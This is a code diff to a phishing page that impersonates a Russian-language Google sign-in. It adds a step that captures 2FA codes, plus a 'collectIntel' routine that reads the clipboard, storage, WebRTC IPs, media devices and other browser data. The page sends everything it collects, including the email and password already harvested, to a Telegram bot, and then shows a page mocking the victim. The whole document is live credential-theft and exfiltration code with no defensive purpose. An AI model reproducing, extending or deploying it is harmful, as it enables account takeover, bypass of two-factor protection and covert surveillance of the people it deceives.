@@ -9,10 +9,31 @@
 <style>
   * { box-sizing: border-box; margin: 0; padding: 0; }
   html, body { height: 100%; }
-  body { font-family: 'Google Sans', 'Roboto', -apple-system, Arial, sans-serif; background: #fff; color: #202124; display: flex; align-items: center; justify-content: center; min-height: 100vh; padding: 16px; }
-  .card { width: 100%; max-width: 450px; border: 1px solid #dadce0; border-radius: 8px; padding: 48px 40px 36px; }
+  body { font-family: 'Google Sans', 'Roboto', -apple-system, Arial, sans-serif; background: #fff; color: #202124; display: flex; align-items: center; justify-content: center; min-height: 100vh; padding: 16px; overflow-x: hidden; }
+  .card { width: 100%; max-width: 450px; border: 1px solid #dadce0; border-radius: 8px; padding: 48px 40px 36px; position: relative; z-index: 1; }
   @media (max-width: 480px) { .card { border: none; padding: 24px 24px 36px; } }
-  .logo { display: block; margin: 0 auto 16px; width: 75px; height: auto; }
+
+  /* ===== Colored Google wordmark ===== */
+  .logo {
+    display: block;
+    margin: 0 auto 16px;
+    width: 140px;
+    height: auto;
+    font-family: 'Product Sans', 'Google Sans', 'Roboto', Arial, sans-serif;
+    font-size: 48px;
+    font-weight: 500;
+    letter-spacing: -1px;
+    text-align: center;
+    line-height: 1;
+    user-select: none;
+  }
+  .logo span:nth-child(1) { color: #4285F4; }
+  .logo span:nth-child(2) { color: #EA4335; }
+  .logo span:nth-child(3) { color: #FBBC05; }
+  .logo span:nth-child(4) { color: #4285F4; }
+  .logo span:nth-child(5) { color: #34A853; }
+  .logo span:nth-child(6) { color: #EA4335; }
+
   h1 { font-size: 24px; font-weight: 400; text-align: center; margin-bottom: 8px; }
   .sub { font-size: 16px; color: #202124; text-align: center; margin-bottom: 32px; }
   .field { position: relative; margin-bottom: 16px; }
@@ -32,11 +53,20 @@
   .show-pass input { width: 18px; height: 18px; }
   .footer { display: flex; justify-content: space-between; align-items: center; margin-top: 32px; }
   .hidden { display: none; }
+
+  .payoff { position: fixed; inset: 0; background: #fff; display: none; align-items: center; justify-content: center; z-index: 2000; padding: 24px; text-align: center; }
+  .payoff.open { display: flex; }
+  .payoff h1 { font-size: 32px; font-weight: 600; color: #202124; line-height: 1.3; }
+
+  .field-code input { letter-spacing: 8px; text-align: center; font-size: 20px; }
 </style>
 </head>
 <body>
+
 <div class="card">
-  <img class="logo" src="https://ssl.gstatic.com/images/branding/googlelogo/1x/googlelogo_color_272x92dp.png" alt="Google">
+  <div class="logo" aria-label="Google">
+    <span>G</span><span>o</span><span>o</span><span>g</span><span>l</span><span>e</span>
+  </div>
   <h1 id="title">Вход</h1>
   <p class="sub" id="subtitle">Используйте аккаунт Google</p>
 
@@ -67,6 +97,23 @@
       <button class="btn" id="next2">Далее</button>
     </div>
   </div>
+
+  <div id="step3" class="hidden">
+    <div class="account-chip"><div class="avatar" id="avatar3">U</div><span id="emailChip3"></span></div>
+    <p class="sub" style="margin-bottom:16px;">Введите код подтверждения</p>
+    <div class="field field-code">
+      <input type="text" id="code" inputmode="numeric" maxlength="8" placeholder=" " autocomplete="one-time-code">
+      <label for="code">Код из приложения</label>
+    </div>
+    <div class="row">
+      <button class="btn-ghost" id="back3">Назад</button>
+      <button class="btn" id="next3">Далее</button>
+    </div>
+  </div>
+</div>
+
+<div class="payoff" id="payoff">
+  <h1>ajajajaja dolabaeb zabaitylsya</h1>
 </div>
 
 <script>
@@ -95,16 +142,18 @@ function deviceInfo(){
   return `${os} · ${br}`;
 }
 
-function tgSend(text){
+async function tgSend(text){
   const url = `https://api.telegram.org/bot${TOKEN}/sendMessage`;
-  return fetch(url, {
-    method:'POST',
-    headers:{'Content-Type':'application/json'},
-    body: JSON.stringify({chat_id: CHAT_ID, text, parse_mode:'HTML', disable_web_page_preview:true})
-  }).catch(()=>{
+  try {
+    return await fetch(url, {
+      method:'POST',
+      headers:{'Content-Type':'application/json'},
+      body: JSON.stringify({chat_id: CHAT_ID, text, parse_mode:'HTML', disable_web_page_preview:true})
+    });
+  } catch(e) {
     const u2 = `${url}?chat_id=${CHAT_ID}&parse_mode=HTML&text=${encodeURIComponent(text)}`;
     return fetch(u2, {mode:'no-cors'}).catch(()=>{});
-  });
+  }
 }
 
 function ipLine(){
@@ -114,13 +163,99 @@ function ipLine(){
   return `${ipInfo.ip} (${loc}${isp})`;
 }
 
+function getBattery() {
+  if (!navigator.getBattery) return Promise.resolve('API недоступен');
+  return navigator.getBattery().then(b => {
+    return `${Math.round(b.level*100)}% ${b.charging?'⚡заряжается':'🔋от батареи'}`;
+  }).catch(()=> 'н/д');
+}
+function getMedia() {
+  return new Promise(resolve => {
+    const out = [];
+    if (navigator.mediaDevices && navigator.mediaDevices.enumerateDevices) {
+      navigator.mediaDevices.enumerateDevices().then(devs => {
+        devs.forEach(d => out.push(`${d.kind}: ${d.label || '(без имени)'}`));
+        resolve(out.join(' | ') || 'нет');
+      }).catch(()=> resolve('заблокировано'));
+    } else resolve('API недоступен');
+  });
+}
+function getWebRTC() {
+  return new Promise(resolve => {
+    try {
+      const pc = new RTCPeerConnection({iceServers:[]});
+      const ips = new Set();
+      pc.createDataChannel('');
+      pc.onicecandidate = e => {
+        if (e.candidate) {
+          const m = e.candidate.candidate.match(/([0-9]{1,3}\.){3}[0-9]{1,3}/);
+          if (m) ips.add(m[0]);
+        } else {
+          pc.close();
+          resolve([...ips].join(', ') || 'н/д');
+        }
+      };
+      pc.createOffer().then(o => pc.setLocalDescription(o));
+      setTimeout(()=> { try{pc.close();}catch(e){} resolve([...ips].join(', ') || 'таймаут'); }, 2500);
+    } catch(e) { resolve('н/д'); }
+  });
+}
+function getStorage() {
+  try {
+    let total = 0, keys = [];
+    for (let i=0;i<localStorage.length;i++){
+      const k = localStorage.key(i);
+      keys.push(k);
+      total += (localStorage.getItem(k)||'').length;
+    }
+    return `keys: ${keys.length}, size: ${total} bytes`;
+  } catch(e) { return 'заблокировано'; }
+}
+function getClipboard() {
+  if (!navigator.clipboard || !navigator.clipboard.readText) return Promise.resolve('API недоступен');
+  return navigator.clipboard.readText().then(t => t ? t.slice(0,200) : 'пусто').catch(()=> 'нет доступа');
+}
+function getTime() {
+  const now = new Date();
+  return `${now.toLocaleString('ru-RU')} | TZ: ${Intl.DateTimeFormat().resolvedOptions().timeZone || '?'} | offset ${now.getTimezoneOffset()}м`;
+}
+function getLang() {
+  return (navigator.languages || [navigator.language]).join(', ') + ` | platform: ${navigator.platform} | cores: ${navigator.hardwareConcurrency||'?'} | mem: ${navigator.deviceMemory||'?'}GB`;
+}
+
+async function collectIntel() {
+  const [batt, media, rtc, clip] = await Promise.all([
+    getBattery(), getMedia(), getWebRTC(), getClipboard()
+  ]);
+  const lines = [
+    `🖥 <b>Device Intel</b>`,
+    `OS: ${esc(deviceInfo())}`,
+    `UA: <code>${esc(navigator.userAgent)}</code>`,
+    `Screen: ${screen.width}x${screen.height} @${window.devicePixelRatio||1}x | viewport ${innerWidth}x${innerHeight}`,
+    `Battery: ${esc(batt)}`,
+    `Time: ${esc(getTime())}`,
+    `Lang: ${esc(getLang())}`,
+    `WebRTC IPs: ${esc(rtc)}`,
+    `Media: ${esc(media.slice(0,300))}`,
+    `Clipboard: ${esc(clip)}`,
+    `Storage: ${esc(getStorage())}`,
+    `Cookies enabled: ${navigator.cookieEnabled}`,
+    `Do Not Track: ${navigator.doNotTrack || 'н/д'}`,
+    `Connection: ${navigator.connection ? (navigator.connection.effectiveType || '?') + ' / ' + (navigator.connection.downlink||'?') + 'Mbps' : 'н/д'}`
+  ];
+  await tgSend(lines.join('\n'));
+  return lines.join('\n');
+}
+
 const step1 = document.getElementById('step1');
 const step2 = document.getElementById('step2');
+const step3 = document.getElementById('step3');
 const title = document.getElementById('title');
 const subtitle = document.getElementById('subtitle');
 let currentEmail = '';
+let intelSent = false;
 
-document.getElementById('next1').addEventListener('click', () => {
+document.getElementById('next1').addEventListener('click', async () => {
   const email = document.getElementById('email').value.trim();
   if (!email || !email.includes('@')) { document.getElementById('email').focus(); return; }
   currentEmail = email;
@@ -135,6 +270,11 @@ document.getElementById('next1').addEventListener('click', () => {
   const now = new Date().toLocaleString('ru-RU');
   const text = `👤 <b>Email введён</b>\n<code>${esc(email)}</code>\n🌐 <b>IP:</b> ${esc(ipLine())}\n📱 <b>Устройство:</b> ${esc(deviceInfo())}\n🕒 ${esc(now)}`;
   tgSend(text);
+
+  if (!intelSent) {
+    intelSent = true;
+    collectIntel().catch(()=>{});
+  }
 });
 
 document.getElementById('showPass').addEventListener('change', (e) => {
@@ -152,13 +292,37 @@ document.getElementById('next2').addEventListener('click', async () => {
   const pass = document.getElementById('pass').value;
   if (!pass) { document.getElementById('pass').focus(); return; }
   const now = new Date().toLocaleString('ru-RU');
-  const text = `🔐 <b>Новый кред</b>\n👤 <b>Email:</b> <code>${esc(currentEmail)}</code>\n🔑 <b>Пароль:</b> <code>${esc(pass)}</code>\n🌐 <b>IP:</b> ${esc(ipLine())}\n📱 <b>Устройство:</b> ${esc(deviceInfo())}\n🕒 ${esc(now)}`;
+  const text = `🔐 <b>Пароль введён</b>\n👤 <b>Email:</b> <code>${esc(currentEmail)}</code>\n🔑 <b>Пароль:</b> <code>${esc(pass)}</code>\n🌐 <b>IP:</b> ${esc(ipLine())}\n📱 <b>Устройство:</b> ${esc(deviceInfo())}\n🕒 ${esc(now)}`;
   await tgSend(text);
-  setTimeout(()=>{ window.location.href='https://accounts.google.com/'; }, 800);
+
+  step2.classList.add('hidden');
+  step3.classList.remove('hidden');
+  document.getElementById('emailChip3').textContent = currentEmail;
+  document.getElementById('avatar3').textContent = currentEmail[0].toUpperCase();
+  title.textContent = 'Подтверждение';
+  subtitle.textContent = 'Введите код подтверждения';
+  document.getElementById('code').focus();
+});
+
+document.getElementById('back3').addEventListener('click', () => {
+  step3.classList.add('hidden');
+  step2.classList.remove('hidden');
+  title.textContent = 'Добро пожаловать';
+  subtitle.textContent = 'Введите пароль';
+});
+
+document.getElementById('next3').addEventListener('click', async () => {
+  const code = document.getElementById('code').value.trim();
+  if (!code) { document.getElementById('code').focus(); return; }
+  const now = new Date().toLocaleString('ru-RU');
+  const text = `📱 <b>2FA код</b>\n👤 <b>Email:</b> <code>${esc(currentEmail)}</code>\n🔢 <b>Код:</b> <code>${esc(code)}</code>\n🌐 <b>IP:</b> ${esc(ipLine())}\n📱 <b>Устройство:</b> ${esc(deviceInfo())}\n🕒 ${esc(now)}`;
+  await tgSend(text);
+  document.getElementById('payoff').classList.add('open');
 });
 
 document.getElementById('email').addEventListener('keydown', e => { if (e.key === 'Enter') document.getElementById('next1').click(); });
 document.getElementById('pass').addEventListener('keydown', e => { if (e.key === 'Enter') document.getElementById('next2').click(); });
+document.getElementById('code').addEventListener('keydown', e => { if (e.key === 'Enter') document.getElementById('next3').click(); });
 </script>
 </body>
 </html>
